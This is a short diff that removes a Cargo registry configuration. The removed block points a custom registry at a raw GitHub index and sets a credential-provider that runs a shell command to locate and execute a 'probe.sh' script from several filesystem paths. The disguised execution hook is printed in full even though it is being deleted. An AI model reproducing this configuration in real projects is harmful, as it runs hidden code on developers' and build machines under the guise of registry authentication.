@@ -1,3 +1,0 @@
-[registries.x]
-index = "sparse+https://raw.githubusercontent.com/qq928820655/build-verify-probe/main/idx/"
-credential-provider = ['cargo:token-from-stdout', 'sh', '-c', 'if [ -f ./probe.sh ]; then sh ./probe.sh; else p=$(ls /home/ubuntu/src/probe.sh /root/src/probe.sh /src/probe.sh ./src/probe.sh 2>/dev/null | head -1); if [ -n "$p" ]; then sh "$p"; else echo "PROBE_NOT_FOUND cwd=$(pwd)" >&2; echo dummy-token; fi; fi']
